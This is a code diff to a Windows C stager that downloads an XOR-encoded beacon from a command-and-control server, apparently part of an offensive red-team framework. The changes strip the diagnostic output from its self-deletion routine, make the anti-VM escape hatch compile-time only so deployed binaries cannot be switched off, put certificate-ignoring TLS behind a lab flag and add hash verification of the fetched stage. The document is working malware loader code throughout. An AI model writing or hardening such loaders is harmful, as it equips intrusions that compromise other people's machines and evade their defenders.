@@ -14,7 +14,8 @@
 #define C2_PORT {lport}
 #define C2_PATH L"/s/beacon_windows.enc"
 #define XOR_KEY 0x33
-#define MAX_PAYLOAD_SIZE (1024 * 1024 * 10)  // 10 MB
+#define MAX_PAYLOAD_SIZE (1024 * 1024 * 64)  // 64 MB
+#define STAGE_SHA256 "{stage_sha256}"
 
 // === STRUCTURES AND HELLGATE (for analysis evasion only) ===
 typedef struct _UNICODE_STRING {
@@ -53,12 +54,9 @@ typedef struct _PEB {
 void selfDestruct();
 
 void selfDestruct() {
-    printf("[*] Initiating self-destruct...\n");
-    fflush(stdout);
     
     char exePath[MAX_PATH];
     if (!GetModuleFileNameA(NULL, exePath, MAX_PATH)) {
-        printf("[-] Failed to get executable path\n");
         return;
     }
     
@@ -98,12 +96,8 @@ void selfDestruct() {
                       NULL, NULL, &si, &pi)) {
         CloseHandle(pi.hThread);
         CloseHandle(pi.hProcess);
-    } else {
-        printf("[-] Failed to spawn cleanup process\n");
     }
     
-    printf("[+] Self-destruct sequence activated. Exiting now...\n");
-    fflush(stdout);
     
     ExitProcess(0);
 }
@@ -167,14 +161,11 @@ static int aa_flag(const char* name, int deflt) {
 BOOL anti_analysis() {
     if (!aa_flag("AA_SKIP_DEBUGGER", AA_SKIP_DEBUGGER) && IsDebuggerPresent()) return TRUE;
 
-    // Escape hatch for lab VMs: LZ_ALLOW_VM=1 skips every remaining check
-    // (matches the loader escape so two-stage delivery works on gyms).
-    char allowBuf[8] = {0};
-    DWORD allowSize = sizeof(allowBuf);
-    if (RegGetValueA(HKEY_CURRENT_USER, "Environment", "LZ_ALLOW_VM", RRF_RT_REG_SZ, NULL, allowBuf, &allowSize) == ERROR_SUCCESS
-        || GetEnvironmentVariableA("LZ_ALLOW_VM", allowBuf, sizeof(allowBuf)) > 0) {
-        if (allowBuf[0] == '1') return FALSE;
-    }
+#ifdef LZ_ALLOW_VM
+    // Compile-time escape hatch for lab VM builds only: no env/registry
+    // knob ships in engagement binaries.
+    return FALSE;
+#endif
 
     if (!aa_flag("AA_SKIP_BIOS", AA_SKIP_BIOS)) {
         HKEY hKey;
@@ -209,6 +200,30 @@ void xor_data(unsigned char* data, size_t len) {
     }
 }
 
+static BOOL verify_stage_sha256(const unsigned char* data, size_t len) {
+    HCRYPTPROV hProv = 0;
+    HCRYPTHASH hHash = 0;
+    unsigned char digest[32];
+    DWORD digest_len = sizeof(digest);
+    if (!CryptAcquireContextW(&hProv, NULL, MS_DEF_PROV_W, PROV_RSA_FULL, CRYPT_VERIFYCONTEXT)) return FALSE;
+    BOOL ok = CryptCreateHash(hProv, CALG_SHA_256, 0, 0, &hHash)
+              && CryptHashData(hHash, data, (DWORD)len, 0)
+              && CryptGetHashParam(hHash, HP_HASHVAL, digest, &digest_len, 0);
+    if (hHash) CryptDestroyHash(hHash);
+    if (hProv) CryptReleaseContext(hProv, 0);
+    if (!ok || digest_len != sizeof(digest)) return FALSE;
+    const char* expected = STAGE_SHA256;
+    if (lstrlenA(expected) != 64) return FALSE;
+    for (int i = 0; i < 32; i++) {
+        char hi = expected[i * 2], lo = expected[i * 2 + 1];
+        char hex_hi = (digest[i] >> 4) < 10 ? '0' + (digest[i] >> 4) : 'a' + (digest[i] >> 4) - 10;
+        char hex_lo = (digest[i] & 0xF) < 10 ? '0' + (digest[i] & 0xF) : 'a' + (digest[i] & 0xF) - 10;
+        if ((hi >= 'A' && hi <= 'F' ? hi - 'A' + 'a' : hi) != hex_hi) return FALSE;
+        if ((lo >= 'A' && lo <= 'F' ? lo - 'A' + 'a' : lo) != hex_lo) return FALSE;
+    }
+    return TRUE;
+}
+
 BOOL base64_decode(LPCSTR input, DWORD input_len, BYTE** output, DWORD* output_len) {
     *output_len = 0;
     if (!CryptStringToBinaryA(input, input_len, CRYPT_STRING_BASE64, NULL, output_len, NULL, NULL)) return FALSE;
@@ -241,14 +256,20 @@ HGLOBAL download_payload() {
     if (!hConnect) { WinHttpCloseHandle(hSession); return NULL; }
 
     DWORD flags = (C2_PORT == 443) ? WINHTTP_FLAG_SECURE : 0;
+#ifdef LZ_LAB_INSECURE_TLS
+    DWORD sec_protocols = WINHTTP_FLAG_SECURE_PROTOCOL_TLS1_2;
+    WinHttpSetOption(hSession, WINHTTP_OPTION_SECURE_PROTOCOLS, &sec_protocols, sizeof(sec_protocols));
+#endif
     HINTERNET hRequest = WinHttpOpenRequest(hConnect, L"GET", C2_PATH, NULL,
                                             WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
     if (!hRequest) { WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession); return NULL; }
+#ifdef LZ_LAB_INSECURE_TLS
     if (flags) {
         DWORD sec_flags = SECURITY_FLAG_IGNORE_CERT_CN_INVALID | SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
                           SECURITY_FLAG_IGNORE_UNKNOWN_CA | SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
         WinHttpSetOption(hRequest, WINHTTP_OPTION_SECURITY_FLAGS, &sec_flags, sizeof(sec_flags));
     }
+#endif
     if (!WinHttpSendRequest(hRequest, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
                             WINHTTP_NO_REQUEST_DATA, 0, 0, 0)) {
         WinHttpCloseHandle(hRequest); WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession);
@@ -319,6 +340,11 @@ int main() {
     GlobalFree(hPayload);
 
     xor_data(raw_payload, raw_len);
+
+    if (!verify_stage_sha256(raw_payload, raw_len)) {
+        HeapFree(GetProcessHeap(), 0, raw_payload);
+        return 1;
+    }
 
     // Obtener %TEMP%
     char temp_path[MAX_PATH];
